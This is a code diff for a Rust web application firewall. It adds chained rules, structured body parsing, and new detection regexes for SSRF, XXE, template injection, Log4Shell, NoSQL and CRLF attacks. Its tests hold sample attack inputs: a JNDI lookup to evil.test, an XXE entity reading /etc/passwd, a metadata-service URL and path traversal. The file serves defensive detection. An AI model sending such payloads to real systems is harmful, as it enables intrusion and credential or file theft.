@@ -1,7 +1,9 @@
 // SPDX-License-Identifier: Apache-2.0
 // Copyright 2026 Beyhan Oğur
-use crate::config::{RuleConfig, RuleKind as ConfigRuleKind, RuleTarget};
+use crate::config::{ChainCondition, RuleConfig, RuleKind as ConfigRuleKind, RuleTarget};
+use crate::fingerprint::FingerprintEngine;
 use crate::normalize::{self, Transform};
+use crate::response::CompiledLeakRules;
 use crate::state::{
     BodyInspectionMode, BodyInspectionSettings, DEFAULT_BODY_INSPECTION_LIMIT_BYTES,
     DEFAULT_MAX_REQUEST_BODY_BYTES, DEFAULT_PARANOIA_LEVEL, HoneypotSettings, HostWafPolicy,
@@ -32,6 +34,7 @@ pub struct RuleSpec {
     pub paranoia_level: u8,
     pub transforms: Vec<Transform>,
     pub crs_id: Option<u32>,
+    pub chain: Vec<ChainCondition>,
 }
 
 impl RuleSpec {
@@ -46,6 +49,7 @@ impl RuleSpec {
             paranoia_level: DEFAULT_PARANOIA_LEVEL,
             transforms: Vec::new(),
             crs_id: None,
+            chain: Vec::new(),
         }
     }
 
@@ -60,6 +64,7 @@ impl RuleSpec {
             paranoia_level: DEFAULT_PARANOIA_LEVEL,
             transforms: Vec::new(),
             crs_id: None,
+            chain: Vec::new(),
         }
     }
 
@@ -108,6 +113,7 @@ impl RuleSpec {
             paranoia_level: cfg.paranoia_level.unwrap_or(DEFAULT_PARANOIA_LEVEL),
             transforms,
             crs_id: cfg.crs_id,
+            chain: cfg.chain.clone(),
         })
     }
 }
@@ -268,6 +274,83 @@ impl RuleGroup {
     }
 }
 
+struct CompiledChainCond {
+    target: RuleTarget,
+    transforms: Vec<Transform>,
+    matcher: ChainMatcher,
+    negate: bool,
+}
+
+enum ChainMatcher {
+    Literal(String),
+    Regex(regex::Regex),
+}
+
+impl CompiledChainCond {
+    fn compile(
+        rule_id: &str,
+        kind: RuleKind,
+        target: RuleTarget,
+        pattern: &str,
+        transforms: Vec<Transform>,
+        negate: bool,
+    ) -> Result<Self, WafError> {
+        let matcher = match kind {
+            RuleKind::Literal => ChainMatcher::Literal(pattern.to_ascii_lowercase()),
+            RuleKind::Regex => {
+                let re = regex::RegexBuilder::new(pattern)
+                    .case_insensitive(true)
+                    .size_limit(10 * 1024 * 1024)
+                    .build()
+                    .map_err(|err| {
+                        WafError::Invalid(format!("rule '{rule_id}' invalid chain regex: {err}"))
+                    })?;
+                ChainMatcher::Regex(re)
+            }
+        };
+        Ok(Self {
+            target,
+            transforms,
+            matcher,
+            negate,
+        })
+    }
+
+    fn matches_fields(&self, fields: &[(FieldContext, String)]) -> bool {
+        let mut hit = false;
+        for (ctx, value) in fields {
+            if !matches_target(self.target, *ctx) || value.is_empty() {
+                continue;
+            }
+            let is_path = matches!(ctx, FieldContext::Path);
+            for variant in normalize::baseline_scan_variants(value, is_path) {
+                let transformed = normalize::apply_transforms(variant.as_ref(), &self.transforms);
+                let matched = match &self.matcher {
+                    ChainMatcher::Literal(needle) => {
+                        transformed.to_ascii_lowercase().contains(needle.as_str())
+                    }
+                    ChainMatcher::Regex(re) => re.is_match(transformed.as_ref()),
+                };
+                if matched {
+                    hit = true;
+                    break;
+                }
+            }
+            if hit {
+                break;
+            }
+        }
+        if self.negate { !hit } else { hit }
+    }
+}
+
+struct CompiledChainRule {
+    id: Arc<str>,
+    category: Arc<str>,
+    score: u32,
+    conditions: Vec<CompiledChainCond>,
+}
+
 struct RuleSet {
     threshold: u32,
     paranoia_level: u8,
@@ -280,7 +363,11 @@ struct RuleSet {
     honeypot: Arc<HoneypotSettings>,
     response_inspection: Arc<ResponseInspectionSettings>,
     connection_pool: Arc<crate::state::ConnectionPoolSettings>,
+    compression: Arc<crate::state::CompressionSettings>,
+    leak_rules: Arc<CompiledLeakRules>,
+    fingerprint: Arc<FingerprintEngine>,
     groups: Vec<RuleGroup>,
+    chain_rules: Vec<CompiledChainRule>,
 }
 
 impl RuleSet {
@@ -298,6 +385,8 @@ impl RuleSet {
         honeypot: Arc<HoneypotSettings>,
         response_inspection: Arc<ResponseInspectionSettings>,
         connection_pool: Arc<crate::state::ConnectionPoolSettings>,
+        compression: Arc<crate::state::CompressionSettings>,
+        fingerprint: Arc<FingerprintEngine>,
     ) -> Result<Self, WafError> {
         if threshold == 0 {
             return Err(WafError::Invalid(
@@ -305,7 +394,13 @@ impl RuleSet {
             ));
         }
 
+        let leak_rules = Arc::new(
+            CompiledLeakRules::from_settings(&response_inspection)
+                .map_err(|err| WafError::Invalid(format!("invalid response leak regex: {err}")))?,
+        );
+
         let mut grouped: Vec<(Vec<Transform>, Vec<RuleSpec>)> = vec![(Vec::new(), Vec::new())];
+        let mut chain_rules: Vec<CompiledChainRule> = Vec::new();
         for rule in rules {
             if rule.id.trim().is_empty() {
                 return Err(WafError::Invalid("rule id must not be empty".to_string()));
@@ -317,6 +412,51 @@ impl RuleSet {
                 )));
             }
             if rule.paranoia_level > paranoia_level {
+                continue;
+            }
+            if !rule.chain.is_empty() {
+                let mut conditions = Vec::with_capacity(1 + rule.chain.len());
+                conditions.push(CompiledChainCond::compile(
+                    &rule.id,
+                    rule.kind,
+                    rule.target,
+                    &rule.pattern,
+                    rule.transforms.clone(),
+                    false,
+                )?);
+                for cond in &rule.chain {
+                    let kind = match cond.kind {
+                        ConfigRuleKind::Literal => RuleKind::Literal,
+                        ConfigRuleKind::Regex => RuleKind::Regex,
+                    };
+                    let mut transforms = Vec::new();
+                    for raw in &cond.transforms {
+                        match Transform::parse_strict(raw) {
+                            Ok(Some(t)) => transforms.push(t),
+                            Ok(None) => {}
+                            Err(reason) => {
+                                return Err(WafError::Invalid(format!(
+                                    "rule '{}' {reason}",
+                                    rule.id
+                                )));
+                            }
+                        }
+                    }
+                    conditions.push(CompiledChainCond::compile(
+                        &rule.id,
+                        kind,
+                        cond.target,
+                        &cond.pattern,
+                        transforms,
+                        cond.negate,
+                    )?);
+                }
+                chain_rules.push(CompiledChainRule {
+                    id: Arc::clone(&rule.id),
+                    category: Arc::clone(&rule.category),
+                    score: rule.score,
+                    conditions,
+                });
                 continue;
             }
             if let Some((_, bucket)) = grouped
@@ -345,8 +485,28 @@ impl RuleSet {
             honeypot,
             response_inspection,
             connection_pool,
+            compression,
+            leak_rules,
+            fingerprint,
             groups,
+            chain_rules,
         })
+    }
+
+    fn eval_chains(&self, fields: &[(FieldContext, String)], verdict: &mut Verdict) {
+        for chain in &self.chain_rules {
+            if verdict.matched.iter().any(|m| m.id == chain.id) {
+                continue;
+            }
+            if chain.conditions.iter().all(|c| c.matches_fields(fields)) {
+                verdict.score = verdict.score.saturating_add(chain.score);
+                verdict.matched.push(MatchedRule {
+                    id: Arc::clone(&chain.id),
+                    category: Arc::clone(&chain.category),
+                    score: chain.score,
+                });
+            }
+        }
     }
 
     fn record(verdict: &mut Verdict, rule: &RuleSpec) {
@@ -447,6 +607,8 @@ pub fn effective_host_settings(global: &WafSettings, policy: &HostWafPolicy) -> 
         syslog: global.syslog.clone(),
         icap: global.icap.clone(),
         connection_pool: global.connection_pool.clone(),
+        compression: global.compression.clone(),
+        fingerprint: global.fingerprint.clone(),
     }
 }
 
@@ -489,6 +651,8 @@ fn build_rule_set(settings: &WafSettings) -> Result<RuleSet, WafError> {
         Arc::new(settings.honeypot.clone()),
         Arc::new(settings.response_inspection.clone()),
         Arc::new(settings.connection_pool.clone()),
+        Arc::new(settings.compression.clone()),
+        Arc::new(FingerprintEngine::from_settings(&settings.fingerprint)),
     )
 }
 
@@ -533,6 +697,8 @@ impl WafEngine {
             Arc::new(HoneypotSettings::default()),
             Arc::new(ResponseInspectionSettings::default()),
             Arc::new(crate::state::ConnectionPoolSettings::default()),
+            Arc::new(crate::state::CompressionSettings::default()),
+            Arc::new(FingerprintEngine::default()),
         )?;
         Ok(Self {
             rules: ArcSwap::from_pointee(set),
@@ -582,6 +748,18 @@ impl WafEngine {
         Arc::clone(&self.rules.load().connection_pool)
     }
 
+    pub fn compression(&self) -> Arc<crate::state::CompressionSettings> {
+        Arc::clone(&self.rules.load().compression)
+    }
+
+    pub fn compiled_leak_rules(&self) -> Arc<CompiledLeakRules> {
+        Arc::clone(&self.rules.load().leak_rules)
+    }
+
+    pub fn fingerprint_engine(&self) -> Arc<FingerprintEngine> {
+        Arc::clone(&self.rules.load().fingerprint)
+    }
+
     /// Evaluates whether a request body should be inspected under the active
     /// `BodyInspectionSettings`. Returns `(should_inspect, is_form_urlencoded)`.
     pub fn should_inspect_body(&self, path: &str, content_type: Option<&str>) -> (bool, bool) {
@@ -602,7 +780,17 @@ impl WafEngine {
         }
         match cfg.mode {
             BodyInspectionMode::Off => (false, false),
-            BodyInspectionMode::Auto => is_inspectable_content_type(content_type),
+            BodyInspectionMode::Auto => {
+                if cfg.inspect_multipart
+                    && content_type
+                        .and_then(|raw| raw.split(';').next())
+                        .is_some_and(|m| m.trim().eq_ignore_ascii_case("multipart/form-data"))
+                {
+                    (true, false)
+                } else {
+                    is_inspectable_content_type(content_type)
+                }
+            }
             BodyInspectionMode::Custom => {
                 let media_type = content_type
                     .and_then(|raw| raw.split(';').next())
@@ -642,6 +830,8 @@ impl WafEngine {
             Arc::clone(&current.honeypot),
             Arc::clone(&current.response_inspection),
             Arc::clone(&current.connection_pool),
+            Arc::clone(&current.compression),
+            Arc::clone(&current.fingerprint),
         )?;
         self.rules.store(Arc::new(set));
         Ok(())
@@ -655,35 +845,136 @@ impl WafEngine {
         Ok(())
     }
 
-    /// Inspect URI path, query, and all header values (normalized first).
+    /// Inspect URI path, query, and all header names and values (normalized first).
     pub fn inspect(&self, req: &RequestHeader) -> Verdict {
         let set = self.rules.load();
         let mut verdict = Verdict::default();
+        let collect_chains = !set.chain_rules.is_empty();
+        let mut chain_fields: Vec<(FieldContext, String)> = Vec::new();
 
         let path = normalize::decode_percent(req.uri.path());
         set.scan_field(&path, FieldContext::Path, &mut verdict);
+        if collect_chains {
+            chain_fields.push((FieldContext::Path, path.into_owned()));
+        }
 
         if let Some(query) = req.uri.query() {
             let decoded_query = normalize::decode_query(query);
             set.scan_field(&decoded_query, FieldContext::Query, &mut verdict);
+            if collect_chains {
+                chain_fields.push((FieldContext::Query, decoded_query.into_owned()));
+            }
         }
 
         for (name, value) in req.headers.iter() {
-            let ctx = if name.as_str().eq_ignore_ascii_case("user-agent") {
+            let header_name = name.as_str();
+            let ctx = if header_name.eq_ignore_ascii_case("user-agent") {
                 FieldContext::UserAgent
-            } else if name.as_str().eq_ignore_ascii_case("referer") {
+            } else if header_name.eq_ignore_ascii_case("referer") {
                 FieldContext::Referer
-            } else if name.as_str().eq_ignore_ascii_case("cookie") {
+            } else if header_name.eq_ignore_ascii_case("cookie") {
                 FieldContext::Cookie
             } else {
                 FieldContext::OtherHeader
             };
+            let decoded_name = normalize::decode_percent(header_name);
+            set.scan_field(&decoded_name, FieldContext::OtherHeader, &mut verdict);
+            if collect_chains {
+                chain_fields.push((FieldContext::OtherHeader, decoded_name.into_owned()));
+            }
             let raw = String::from_utf8_lossy(value.as_bytes());
             let decoded = normalize::decode_percent(raw.as_ref());
             set.scan_field(&decoded, ctx, &mut verdict);
+            if collect_chains {
+                chain_fields.push((ctx, decoded.into_owned()));
+            }
+        }
+
+        if collect_chains {
+            set.eval_chains(&chain_fields, &mut verdict);
         }
 
         verdict.mode = set.mode;
+        verdict.would_block = verdict.score >= set.threshold;
+        verdict.blocked = verdict.would_block && set.mode == WafMode::Block;
+        verdict
+    }
+
+    /// Inspect a bounded request body buffer using structural parsers for JSON,
+    /// XML, and `multipart/form-data` (skipping binary file payloads), combined
+    /// with the prior header/path/query verdict.
+    pub fn inspect_body_structured(
+        &self,
+        body: &[u8],
+        content_type: Option<&str>,
+        existing_score: u32,
+        existing_matched: &[MatchedRule],
+    ) -> Verdict {
+        let set = self.rules.load();
+        let mut verdict = Verdict {
+            score: existing_score,
+            matched: existing_matched.to_vec(),
+            mode: set.mode,
+            would_block: false,
+            blocked: false,
+        };
+        let collect_chains = !set.chain_rules.is_empty();
+        let mut chain_fields: Vec<(FieldContext, String)> = Vec::new();
+        let mut scan = |field: &str| {
+            if field.is_empty() {
+                return;
+            }
+            set.scan_field(field, FieldContext::Body, &mut verdict);
+            if collect_chains && chain_fields.len() < 256 {
+                chain_fields.push((FieldContext::Body, field.to_owned()));
+            }
+        };
+
+        let media_type = content_type
+            .and_then(|raw| raw.split(';').next())
+            .map(|s| s.trim().to_ascii_lowercase())
+            .unwrap_or_default();
+
+        if media_type == "application/x-www-form-urlencoded" {
+            let raw = String::from_utf8_lossy(body);
+            let decoded = normalize::decode_query(raw.as_ref());
+            scan(decoded.as_ref());
+        } else if media_type == "application/json" || media_type.ends_with("+json") {
+            let mut extracted = Vec::new();
+            if let Ok(value) = serde_json::from_slice::<serde_json::Value>(body) {
+                extract_json_strings(&value, 0, &mut extracted);
+                for item in &extracted {
+                    scan(item);
+                }
+            } else {
+                let raw = String::from_utf8_lossy(body);
+                let decoded = normalize::decode_percent(raw.as_ref());
+                scan(decoded.as_ref());
+            }
+        } else if media_type == "application/xml"
+            || media_type == "text/xml"
+            || media_type.ends_with("+xml")
+        {
+            let raw = String::from_utf8_lossy(body);
+            let extracted = extract_xml_segments(raw.as_ref());
+            for item in &extracted {
+                scan(item);
+            }
+            scan(raw.as_ref());
+        } else if media_type == "multipart/form-data" {
+            if let Some(boundary) = extract_multipart_boundary(content_type.unwrap_or("")) {
+                inspect_multipart_parts(body, &boundary, &mut scan);
+            }
+        } else {
+            let raw = String::from_utf8_lossy(body);
+            let decoded = normalize::decode_percent(raw.as_ref());
+            scan(decoded.as_ref());
+        }
+
+        if collect_chains && !chain_fields.is_empty() {
+            set.eval_chains(&chain_fields, &mut verdict);
+        }
+
         verdict.would_block = verdict.score >= set.threshold;
         verdict.blocked = verdict.would_block && set.mode == WafMode::Block;
         verdict
@@ -698,24 +989,202 @@ impl WafEngine {
         existing_score: u32,
         existing_matched: &[MatchedRule],
     ) -> Verdict {
-        let set = self.rules.load();
-        let mut verdict = Verdict {
-            score: existing_score,
-            matched: existing_matched.to_vec(),
-            mode: set.mode,
-            would_block: false,
-            blocked: false,
-        };
-        let raw = String::from_utf8_lossy(body);
-        let decoded = if form_urlencoded {
-            normalize::decode_query(raw.as_ref())
+        let ct = if form_urlencoded {
+            Some("application/x-www-form-urlencoded")
         } else {
-            normalize::decode_percent(raw.as_ref())
+            None
         };
-        set.scan_field(&decoded, FieldContext::Body, &mut verdict);
-        verdict.would_block = verdict.score >= set.threshold;
-        verdict.blocked = verdict.would_block && set.mode == WafMode::Block;
-        verdict
+        self.inspect_body_structured(body, ct, existing_score, existing_matched)
+    }
+}
+
+fn extract_json_strings(value: &serde_json::Value, depth: usize, out: &mut Vec<String>) {
+    if depth > 16 || out.len() >= 256 {
+        return;
+    }
+    match value {
+        serde_json::Value::String(s) => out.push(s.clone()),
+        serde_json::Value::Array(items) => {
+            for item in items {
+                extract_json_strings(item, depth + 1, out);
+                if out.len() >= 256 {
+                    break;
+                }
+            }
+        }
+        serde_json::Value::Object(map) => {
+            for (k, v) in map {
+                if out.len() >= 256 {
+                    break;
+                }
+                out.push(k.clone());
+                extract_json_strings(v, depth + 1, out);
+            }
+        }
+        _ => {}
+    }
+}
+
+fn extract_xml_segments(input: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut rest = input;
+    while out.len() < 256 {
+        let Some(lt) = rest.find('<') else {
+            let text = rest.trim();
+            if !text.is_empty() {
+                out.push(text.to_string());
+            }
+            break;
+        };
+        let text = rest[..lt].trim();
+        if !text.is_empty() {
+            out.push(text.to_string());
+        }
+        let after_lt = &rest[lt..];
+        let Some(gt) = after_lt.find('>') else {
+            out.push(after_lt.to_string());
+            break;
+        };
+        let tag = &after_lt[..=gt];
+        let upper = tag.to_ascii_uppercase();
+        if upper.starts_with("<!DOCTYPE") || upper.starts_with("<!ENTITY") {
+            out.push(tag.to_string());
+        } else {
+            // Extract quoted attribute values.
+            let mut attr_rest = tag;
+            while let Some(pos) = attr_rest.find(['"', '\'']) {
+                let quote = attr_rest[pos..].chars().next().unwrap_or('"');
+                let inner = &attr_rest[pos + quote.len_utf8()..];
+                if let Some(end) = inner.find(quote) {
+                    let val = &inner[..end];
+                    if !val.is_empty() && out.len() < 256 {
+                        out.push(val.to_string());
+                    }
+                    attr_rest = &inner[end + quote.len_utf8()..];
+                } else {
+                    break;
+                }
+            }
+        }
+        rest = &after_lt[gt + 1..];
+    }
+    out
+}
+
+fn extract_multipart_boundary(content_type: &str) -> Option<String> {
+    for part in content_type.split(';').skip(1) {
+        let trimmed = part.trim();
+        if let Some((k, v)) = trimmed.split_once('=')
+            && k.trim().eq_ignore_ascii_case("boundary")
+        {
+            let val = v.trim().trim_matches('"').trim_matches('\'');
+            if !val.is_empty() && val.len() <= 200 {
+                return Some(val.to_string());
+            }
+        }
+    }
+    None
+}
+
+fn is_binary_part_content_type(content_type: Option<&str>) -> bool {
+    let Some(raw) = content_type else {
+        return false;
+    };
+    let media = raw
+        .split(';')
+        .next()
+        .unwrap_or("")
+        .trim()
+        .to_ascii_lowercase();
+    media.starts_with("image/")
+        || media.starts_with("video/")
+        || media.starts_with("audio/")
+        || matches!(
+            media.as_str(),
+            "application/octet-stream"
+                | "application/pdf"
+                | "application/zip"
+                | "application/gzip"
+                | "application/x-gzip"
+                | "application/x-tar"
+                | "application/x-7z-compressed"
+                | "font/woff"
+                | "font/woff2"
+        )
+}
+
+fn inspect_multipart_parts(body: &[u8], boundary: &str, scan: &mut impl FnMut(&str)) {
+    let delim = format!("--{boundary}");
+    let delim_bytes = delim.as_bytes();
+    let mut parts_seen = 0usize;
+    let mut cursor = 0usize;
+    while parts_seen < 64 && cursor < body.len() {
+        let Some(rel_start) = body[cursor..]
+            .windows(delim_bytes.len())
+            .position(|w| w == delim_bytes)
+        else {
+            break;
+        };
+        let after_delim = cursor + rel_start + delim_bytes.len();
+        if body[after_delim..].starts_with(b"--") {
+            break;
+        }
+        let content_start = if body[after_delim..].starts_with(b"\r\n") {
+            after_delim + 2
+        } else if body[after_delim..].starts_with(b"\n") {
+            after_delim + 1
+        } else {
+            after_delim
+        };
+        let Some(rel_end) = body[content_start..]
+            .windows(delim_bytes.len())
+            .position(|w| w == delim_bytes)
+        else {
+            break;
+        };
+        let part = &body[content_start..content_start + rel_end];
+        cursor = content_start + rel_end;
+        parts_seen += 1;
+
+        let header_split = part
+            .windows(4)
+            .position(|w| w == b"\r\n\r\n")
+            .map(|p| (p, p + 4))
+            .or_else(|| {
+                part.windows(2)
+                    .position(|w| w == b"\n\n")
+                    .map(|p| (p, p + 2))
+            });
+        let Some((hdr_end, body_start)) = header_split else {
+            continue;
+        };
+        let headers_str = String::from_utf8_lossy(&part[..hdr_end]);
+        let mut part_ct: Option<String> = None;
+        for line in headers_str.lines() {
+            let trimmed = line.trim();
+            if trimmed.is_empty() {
+                continue;
+            }
+            if let Some((k, v)) = trimmed.split_once(':') {
+                let k_lc = k.trim().to_ascii_lowercase();
+                let v_trim = v.trim();
+                if k_lc == "content-type" {
+                    part_ct = Some(v_trim.to_string());
+                }
+                scan(v_trim);
+            }
+        }
+        if is_binary_part_content_type(part_ct.as_deref()) {
+            continue;
+        }
+        let mut part_body = &part[body_start..];
+        if let Some(stripped) = part_body.strip_suffix(b"\r\n") {
+            part_body = stripped;
+        } else if let Some(stripped) = part_body.strip_suffix(b"\n") {
+            part_body = stripped;
+        }
+        let body_str = String::from_utf8_lossy(part_body);
+        scan(body_str.as_ref());
     }
 }
 
@@ -796,6 +1265,75 @@ pub fn builtin_rules() -> Vec<RuleSpec> {
             r"\b(?:cmd|powershell|bash)\s+(?:/c|-c)\b",
             7,
         ),
+        // SSRF rules
+        RuleSpec::regex(
+            "ssrf-cloud-metadata",
+            "ssrf",
+            r"(?:169\.254\.169\.254|metadata\.google\.internal|100\.100\.100\.200)",
+            8,
+        ),
+        RuleSpec::regex(
+            "ssrf-dangerous-scheme",
+            "ssrf",
+            r"\b(?:gopher|dict|ldap|ldaps)://|file:///",
+            7,
+        ),
+        RuleSpec::regex(
+            "ssrf-loopback-url",
+            "ssrf",
+            r"https?://(?:127\.0\.0\.1|localhost|0\.0\.0\.0|\[\::1?\])(?::\d+)?",
+            5,
+        )
+        .with_paranoia_level(2),
+        // XXE rules
+        RuleSpec::regex(
+            "xxe-entity-external",
+            "xxe",
+            r"<!entity\b[^>]*\b(?:system|public)\b",
+            8,
+        ),
+        RuleSpec::regex(
+            "xxe-doctype-entity",
+            "xxe",
+            r"<!doctype\b[^>]*\[[^\]]*<!entity\b",
+            8,
+        ),
+        RuleSpec::regex("xxe-stream-wrapper", "xxe", r"\b(?:expect|jar)://", 7)
+            .with_paranoia_level(2),
+        // SSTI rules
+        RuleSpec::regex(
+            "ssti-template-rce",
+            "ssti",
+            r"(?:__class__|__mro__|__subclasses__|__globals__|freemarker\.template\.utility|t\(java\.lang\.runtime\)|#\{.*runtime)",
+            8,
+        ),
+        RuleSpec::regex("ssti-jinja-expr", "ssti", r"\{\{[^}]{1,80}\}\}", 4).with_paranoia_level(3),
+        // JNDI / Log4Shell rules
+        RuleSpec::regex(
+            "jndi-log4shell",
+            "jndi",
+            r"\$\{\s*(?:jndi|lower|upper|env|sys|java|date)\s*:",
+            9,
+        ),
+        // NoSQLi rules
+        RuleSpec::regex(
+            "nosqli-mongo-operator",
+            "nosqli",
+            r#"(?:\"\$(?:ne|gt|gte|lt|lte|in|nin|or|and|where|exists|regex)\"\s*:|\[\$(?:ne|gt|gte|lt|lte|regex)\])"#,
+            7,
+        ),
+        RuleSpec::regex("nosqli-js-where", "nosqli", r"\$(?:where|function)\b", 6)
+            .with_paranoia_level(2),
+        // HTTP protocol anomaly rules
+        RuleSpec::regex(
+            "protocol-crlf-injection",
+            "protocol",
+            r"(?:\r\n|\n|\r)(?:set-cookie|location|content-length|transfer-encoding)\s*:",
+            7,
+        )
+        .with_paranoia_level(2),
+        RuleSpec::regex("protocol-null-byte", "protocol", r"(?:%00|\x00)", 5)
+            .with_paranoia_level(2),
     ]
 }
 
@@ -820,6 +1358,7 @@ mod tests {
                 burst_size: None,
                 uri_requests_per_second: None,
                 uri_burst_size: None,
+                ..Default::default()
             },
             blacklist_ips: Vec::new(),
             allowlist_ips: Vec::new(),
@@ -843,6 +1382,7 @@ mod tests {
             syslog: crate::state::SyslogSettings::default(),
             icap: crate::state::IcapSettings::default(),
             connection_pool: crate::state::ConnectionPoolSettings::default(),
+            compression: crate::state::CompressionSettings::default(),
             ..Default::default()
         }
     }
@@ -859,6 +1399,7 @@ mod tests {
             paranoia_level: Some(2),
             transforms: vec!["html_entity_decode".to_string(), "lowercase".to_string()],
             crs_id: Some(1),
+            chain: Vec::new(),
         };
         let mut cfg = settings(5, vec![rule]);
         cfg.rule_mode = RuleMode::CustomOnly;
@@ -891,6 +1432,7 @@ mod tests {
             paranoia_level: None,
             transforms: vec!["not-a-transform".to_string()],
             crs_id: None,
+            chain: Vec::new(),
         };
         let bad_cfg = settings(5, vec![bad_rule]);
         assert!(matches!(
@@ -1492,6 +2034,7 @@ mod tests {
             mode: BodyInspectionMode::Auto,
             content_types: Vec::new(),
             excluded_paths: vec!["/upload".to_string()],
+            inspect_multipart: false,
         };
         let waf = WafEngine::from_settings(&cfg).unwrap();
         assert_eq!(
@@ -1511,6 +2054,7 @@ mod tests {
                 "application/x-www-form-urlencoded".to_string(),
             ],
             excluded_paths: Vec::new(),
+            inspect_multipart: false,
         };
         waf.apply_settings(&cfg).unwrap();
         assert_eq!(
@@ -1572,6 +2116,7 @@ mod tests {
                 mode: BodyInspectionMode::Off,
                 content_types: Vec::new(),
                 excluded_paths: Vec::new(),
+                inspect_multipart: false,
             }),
         };
         let merged = effective_host_settings(&global, &policy);
@@ -1594,5 +2139,129 @@ mod tests {
         );
         assert_eq!(custom_merged.rules.len(), 1);
         assert_eq!(custom_merged.rules[0].id, "host-rule");
+    }
+
+    #[test]
+    fn header_name_scan_and_new_builtin_categories_detect_attacks() {
+        let mut cfg = settings(5, Vec::new());
+        cfg.paranoia_level = 3;
+        let waf = WafEngine::from_settings(&cfg).unwrap();
+
+        let mut hdr_req = get_request(b"/");
+        hdr_req.insert_header("X-Script-Evil", "ok").unwrap();
+        let mut custom_cfg = settings(
+            5,
+            vec![RuleConfig {
+                id: "hdr-name-hit".to_string(),
+                category: "custom".to_string(),
+                kind: ConfigRuleKind::Literal,
+                target: RuleTarget::Headers,
+                pattern: "x-script-evil".to_string(),
+                score: 5,
+                ..Default::default()
+            }],
+        );
+        custom_cfg.rule_mode = RuleMode::CustomOnly;
+        let custom_waf = WafEngine::from_settings(&custom_cfg).unwrap();
+        assert!(custom_waf.inspect(&hdr_req).blocked);
+
+        let ssrf_req = get_request(b"/?url=http://169.254.169.254/latest/meta-data/");
+        assert!(waf.inspect(&ssrf_req).blocked);
+        let jndi_req = get_request(b"/?q=${jndi:ldap://evil.test/a}");
+        assert!(waf.inspect(&jndi_req).blocked);
+        let ssti_req = get_request(b"/?t={{config.__class__.__mro__}}");
+        assert!(waf.inspect(&ssti_req).blocked);
+        let nosqli_req = get_request(b"/?filter[$ne]=1");
+        assert!(waf.inspect(&nosqli_req).blocked);
+        let null_req = get_request(b"/?file=index.php%00.png");
+        assert!(
+            waf.inspect(&null_req)
+                .matched
+                .iter()
+                .any(|m| m.category.as_ref() == "protocol")
+        );
+    }
+
+    #[test]
+    fn structured_body_inspection_json_xml_and_multipart() {
+        let mut cfg = settings(5, Vec::new());
+        cfg.body_inspection.inspect_multipart = true;
+        let waf = WafEngine::from_settings(&cfg).unwrap();
+
+        // JSON unicode escape decoded by serde_json before scanning
+        let json_body = br#"{"msg":"\u003cscript\u003ealert(1)\u003c/script\u003e"}"#;
+        let json_v = waf.inspect_body_structured(json_body, Some("application/json"), 0, &[]);
+        assert!(json_v.blocked, "{json_v:?}");
+
+        // XML XXE external entity
+        let xml_body = br#"<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>"#;
+        let xml_v = waf.inspect_body_structured(xml_body, Some("application/xml"), 0, &[]);
+        assert!(xml_v.blocked, "{xml_v:?}");
+        assert!(xml_v.matched.iter().any(|m| m.category.as_ref() == "xxe"));
+
+        // Multipart: malicious text field caught, binary image payload skipped
+        assert_eq!(
+            waf.should_inspect_body("/upload", Some("multipart/form-data; boundary=BOUND")),
+            (true, false)
+        );
+        let mp_bad = concat!(
+            "--BOUND\r\n",
+            "Content-Disposition: form-data; name=\"file\"; filename=\"../../etc/passwd\"\r\n",
+            "Content-Type: image/png\r\n\r\n",
+            "<script>ignored_in_binary_part</script>\r\n",
+            "--BOUND--\r\n"
+        );
+        let mp_v = waf.inspect_body_structured(
+            mp_bad.as_bytes(),
+            Some("multipart/form-data; boundary=BOUND"),
+            0,
+            &[],
+        );
+        assert!(
+            mp_v.matched
+                .iter()
+                .any(|m| m.id.as_ref() == "lfi-dotdot-slash")
+        );
+        assert!(
+            !mp_v
+                .matched
+                .iter()
+                .any(|m| m.id.as_ref() == "xss-script-tag")
+        );
+    }
+
+    #[test]
+    fn chained_rule_requires_all_conditions_and_respects_negate() {
+        let mut cfg = settings(
+            5,
+            vec![RuleConfig {
+                id: "chain-admin".to_string(),
+                category: "custom".to_string(),
+                kind: ConfigRuleKind::Literal,
+                target: RuleTarget::Path,
+                pattern: "/admin".to_string(),
+                score: 5,
+                chain: vec![crate::config::ChainCondition {
+                    kind: ConfigRuleKind::Literal,
+                    target: RuleTarget::Headers,
+                    pattern: "trusted-ok".to_string(),
+                    transforms: Vec::new(),
+                    negate: true,
+                }],
+                ..Default::default()
+            }],
+        );
+        cfg.rule_mode = RuleMode::CustomOnly;
+        let waf = WafEngine::from_settings(&cfg).unwrap();
+
+        let untrusted = get_request(b"/admin/panel");
+        assert!(waf.inspect(&untrusted).blocked);
+
+        let mut trusted = get_request(b"/admin/panel");
+        trusted.insert_header("X-Auth", "trusted-ok").unwrap();
+        assert!(!waf.inspect(&trusted).blocked);
+
+        let public = get_request(b"/home");
+        assert!(!waf.inspect(&public).blocked);
     }
 }
